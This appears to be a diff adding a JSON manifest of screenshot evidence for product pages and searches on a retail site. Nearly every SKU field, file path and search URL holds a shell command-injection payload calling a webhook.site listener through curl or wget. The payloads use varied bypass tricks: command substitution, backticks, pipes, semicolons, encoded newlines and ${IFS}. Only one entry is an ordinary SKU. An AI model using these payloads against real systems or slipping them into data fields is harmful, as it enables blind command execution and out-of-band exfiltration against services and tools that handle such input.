@@ -1,0 +1,312 @@
+{
+  "timezone": "America/Sao_Paulo",
+  "generated_at": "2026-12-18T08:08:00-03:00",
+  "files": [
+    {
+      "sku": "$(curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-dollar)",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/$(curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-dollar)_20261218_080607_PDP.png",
+      "captured_at": "2026-12-18T08:06:07-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "c747227fd1b86883618facd7ec91c2106451bbb945f5247636d1a0e4d666356a"
+    },
+    {
+      "sku": "$(curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-dollar)",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/$(curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-dollar)_20261218_080552_PLP.png",
+      "captured_at": "2026-12-18T08:05:52-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3A%24%28curl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-dollar%29&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "8ef5bbf15479aaf1329b79e8cfc82fa0bd1741c03acd941d6980188b3821bf88"
+    },
+    {
+      "sku": "$(curl${IFS}-s${IFS}https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifssub)",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/$(curl${IFS}-s${IFS}https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifssub)_20261218_080645_PDP.png",
+      "captured_at": "2026-12-18T08:06:45-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "d6e488c34b4b795b2cd281ca05eeb4150c9dcc9df48035162a7db9753dcb1d2d"
+    },
+    {
+      "sku": "$(curl${IFS}-s${IFS}https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifssub)",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/$(curl${IFS}-s${IFS}https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifssub)_20261218_080629_PLP.png",
+      "captured_at": "2026-12-18T08:06:29-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3A%24%28curl%24%7BIFS%7D-s%24%7BIFS%7Dhttps%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-ifssub%29&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "9b4b96ea8c2d139bb9227281760427ba313aecaf4cb25da658e2a069e2dfd5d6"
+    },
+    {
+      "sku": ";wget -qO- https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-wget",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/;wget -qO- https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-wget_20261218_080646_PDP.png",
+      "captured_at": "2026-12-18T08:06:46-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "0e3de63d091680dff1ed0a6c418012e064c9dea4a117d14d89f69e96123a0e58"
+    },
+    {
+      "sku": ";wget -qO- https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-wget",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/;wget -qO- https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-wget_20261218_080631_PLP.png",
+      "captured_at": "2026-12-18T08:06:31-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3A%3Bwget%20-qO-%20https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-wget",
+      "sha256": "ff2f320f972a975e4c9baee4541cc056e484a27367a8120967938be65659e1f6"
+    },
+    {
+      "sku": "EXFE5GBB",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/EXFE5GBB_20261218_080725_PDP.png",
+      "captured_at": "2026-12-18T08:07:25-03:00",
+      "url": "https://site.fastshop.com.br/fogao-de-piso-electrolux-05-bocas-efficient-mesa-de-vidro--grades-individuais-de-ferro-fundido---fe5gb-exfe5gb_prd-94657/p",
+      "sha256": "037204ff0d456f0af3561bee893ceab3f8ff802b70cae241c4497130d744ba8a"
+    },
+    {
+      "sku": "EXFE5GBB",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/EXFE5GBB_20261218_080710_PLP.png",
+      "captured_at": "2026-12-18T08:07:10-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AEXFE5GBB&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "412e5812aa7c8853f228fec4912d3d0f6813478a7fa95fbc69720337405c7b60"
+    },
+    {
+      "sku": "X\";curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-q1",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X\";curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-q1_20261218_080712_PDP.png",
+      "captured_at": "2026-12-18T08:07:12-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "857f4f075db0823cdb0a7c6996dd19949296ff9315d0da6c33c2b2b027f1df31"
+    },
+    {
+      "sku": "X\";curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-q1",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X\";curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-q1_20261218_080653_PLP.png",
+      "captured_at": "2026-12-18T08:06:53-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%22%3Bcurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-q1&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "fc7c683e148fb493b4c5d40478273eb915ebd4ae14d026bd33819e4f7fcce4cb"
+    },
+    {
+      "sku": "X%0acurl%20-s%20https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pct",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X%0acurl%20-s%20https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pct_20261218_080715_PDP.png",
+      "captured_at": "2026-12-18T08:07:15-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "3f3ff962746363e5bc53ee8f86b42e439b415df2832b8c1f1136b8cdc3a8fd32"
+    },
+    {
+      "sku": "X%0acurl%20-s%20https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pct",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X%0acurl%20-s%20https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pct_20261218_080658_PLP.png",
+      "captured_at": "2026-12-18T08:06:58-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%250acurl%2520-s%2520https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-pct&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "3c3d1c47f6d6fe678ab5ce49d93bf3af2f44bc8cacd1e533aaa31d015c98dc95"
+    },
+    {
+      "sku": "X&&curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-and",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X&&curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-and_20261218_080611_PDP.png",
+      "captured_at": "2026-12-18T08:06:11-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "cdfcb791ac5a3ad7ca7863ea6acd8f1d9a5796022c391edccb27cb309a555f19"
+    },
+    {
+      "sku": "X&&curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-and",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X&&curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-and_20261218_080550_PLP.png",
+      "captured_at": "2026-12-18T08:05:50-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%26%26curl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-and&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "e374c54846d096b4f5440a017d074f8d6ba5bf5b66d3055eee0138bcdf97c346"
+    },
+    {
+      "sku": "X';curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-sq;'",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X';curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-sq;'_20261218_080719_PDP.png",
+      "captured_at": "2026-12-18T08:07:19-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "d2fa64b82e5d8c099c50fc753833c8a91fded401366c6435c04120d38b6265cf"
+    },
+    {
+      "sku": "X';curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-sq;'",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X';curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-sq;'_20261218_080705_PLP.png",
+      "captured_at": "2026-12-18T08:07:05-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%27%3Bcurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-sq%3B%27&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "7faceb0571fbb6a543d19934b17e096c8531090061d855814ad5e7b0e3e24854"
+    },
+    {
+      "sku": "X;${IFS}curl${IFS}https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifs",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X;${IFS}curl${IFS}https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifs_20261218_080639_PDP.png",
+      "captured_at": "2026-12-18T08:06:39-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "aabaa9c0c5a22b2ca64a02e725d0e3a4eedf0fcb7423118628a5480ed580965a"
+    },
+    {
+      "sku": "X;${IFS}curl${IFS}https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifs",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X;${IFS}curl${IFS}https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-ifs_20261218_080623_PLP.png",
+      "captured_at": "2026-12-18T08:06:23-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%3B%24%7BIFS%7Dcurl%24%7BIFS%7Dhttps%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-ifs&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "60dbc189768da3718451f7705f11fcd3a386baa1d39d3d2f3cd58b8b7e63e5bb"
+    },
+    {
+      "sku": "X;curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl2",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X;curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl2_20261218_080722_PDP.png",
+      "captured_at": "2026-12-18T08:07:22-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "d8a896e737c8746191cf657165780a4e5e3dfd57459ac7550cf9f97c464d4326"
+    },
+    {
+      "sku": "X;curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl2",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X;curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl2_20261218_080707_PLP.png",
+      "captured_at": "2026-12-18T08:07:07-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%3Bcurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-nl2&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "417e68ab28b0344bfbfc8469a2cd50124e2402bd07a82cb838e5654094319adb"
+    },
+    {
+      "sku": "X;curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-semi",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X;curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-semi_20261218_080607_PDP.png",
+      "captured_at": "2026-12-18T08:06:07-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "ae27d2cf011b0615bbb3d8048af49185f8dfd7d579e518ec51e71e970a0ad348"
+    },
+    {
+      "sku": "X;curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-semi",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X;curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-semi_20261218_080553_PLP.png",
+      "captured_at": "2026-12-18T08:05:53-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%3Bcurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-semi&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "c98e6651ba6f04eed7f0648b73e67c97f3c02154b2a0aa7d7e87f6eec7a5b768"
+    },
+    {
+      "sku": "X@https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-at",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X@https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-at_20261218_080645_PDP.png",
+      "captured_at": "2026-12-18T08:06:45-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "f05b5f3af9725a04ae6eb4c84b255fb75b8e8bd6f98c79b0335ed861d7f7571e"
+    },
+    {
+      "sku": "X@https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-at",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X@https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-at_20261218_080629_PLP.png",
+      "captured_at": "2026-12-18T08:06:29-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%40https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-at&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "f0528781ea1a23e5a4e889f50da2f2b3724b8495d7593ef52ba0e99fbc55543c"
+    },
+    {
+      "sku": "X\\n;curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-backslash",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X/n;curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-backslash_20261218_080723_PDP.png",
+      "captured_at": "2026-12-18T08:07:23-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "cc862d549e64065c48a6dd84291331567777306b72d4dfe325f409d80f993989"
+    },
+    {
+      "sku": "X\\n;curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-backslash",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X/n;curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-backslash_20261218_080709_PLP.png",
+      "captured_at": "2026-12-18T08:07:09-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%5Cn%3Bcurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-backslash&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "5fbd8eb349b1240ede00238caad81694590ac56457143fbc91252fcf3f677a44"
+    },
+    {
+      "sku": "Xcurl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/Xcurl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl_20261218_080605_PDP.png",
+      "captured_at": "2026-12-18T08:06:05-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "5febe618469b0e7a79d8e3b2d36218deea04e74b3fa9fe231f608a0d508479a7"
+    },
+    {
+      "sku": "Xcurl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/Xcurl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-nl_20261218_080550_PLP.png",
+      "captured_at": "2026-12-18T08:05:50-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AXcurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-nl&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "e41f5bf5d0a128af549e5694aab5c1648b87bf1c6333294e8ff281719422091f"
+    },
+    {
+      "sku": "X|curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pipe",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/X|curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pipe_20261218_080607_PDP.png",
+      "captured_at": "2026-12-18T08:06:07-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "64dbd7b2392fd58c8d80b8294b6ac85fef4da16d4419cc1820ea5bad026cc144"
+    },
+    {
+      "sku": "X|curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pipe",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/X|curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-pipe_20261218_080553_PLP.png",
+      "captured_at": "2026-12-18T08:05:53-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3AX%7Ccurl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-pipe&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "2540c6e37015877d66a5274395cc1399d4dcb20a41fda236eb54e7d5a8a1c17c"
+    },
+    {
+      "sku": "`curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-bt`",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/`curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-bt`_20261218_080607_PDP.png",
+      "captured_at": "2026-12-18T08:06:07-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "d280f9c58f54dfc1a9c977c7338b94d63e1b126f9da0ca8eb008f09add6e4b36"
+    },
+    {
+      "sku": "`curl -s https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-bt`",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/`curl -s https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-bt`_20261218_080552_PLP.png",
+      "captured_at": "2026-12-18T08:05:52-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3A%60curl+-s+https%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-bt%60&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "0500cea41f6ed05999d562acec415a651fb38fd05fd25a75e925e847d507140d"
+    },
+    {
+      "sku": "https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-raw",
+      "group": "IN",
+      "name": "PDP",
+      "path": "Evidencias_PDP/IN/https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-raw_20261218_080649_PDP.png",
+      "captured_at": "2026-12-18T08:06:49-03:00",
+      "url": "https://site.fastshop.com.br/fone-de-ouvido-sem-fio-philips-tat1108-tws-bluetooth-com-microfone--formato-em-haste--ipx4-e-bateria-15-horas-branco-pitat1108bco_prd-4615/p",
+      "sha256": "3b83bbad73a58c12082dae771eadee8c725b62b9eff54eb598d7f8dd83f8168f"
+    },
+    {
+      "sku": "https://webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-raw",
+      "group": "IN",
+      "name": "PLP",
+      "path": "Evidencias_PLP/IN/https:/webhook.site/3d60ec23-b608-416f-ba98-c29ded185b07/i237-raw_20261218_080631_PLP.png",
+      "captured_at": "2026-12-18T08:06:31-03:00",
+      "url": "https://site.fastshop.com.br/s?q=sku.reference%3Ahttps%3A%2F%2Fwebhook.site%2F3d60ec23-b608-416f-ba98-c29ded185b07%2Fi237-raw&fuzzy=0&operator=and&facets=fuzzy%2Coperator&sort=score_desc&page=0",
+      "sha256": "bb3d4a0f5b449c18d19f729ba8a0afcc9729979e06eda422e5894e68317478c7"
+    }
+  ]
+}
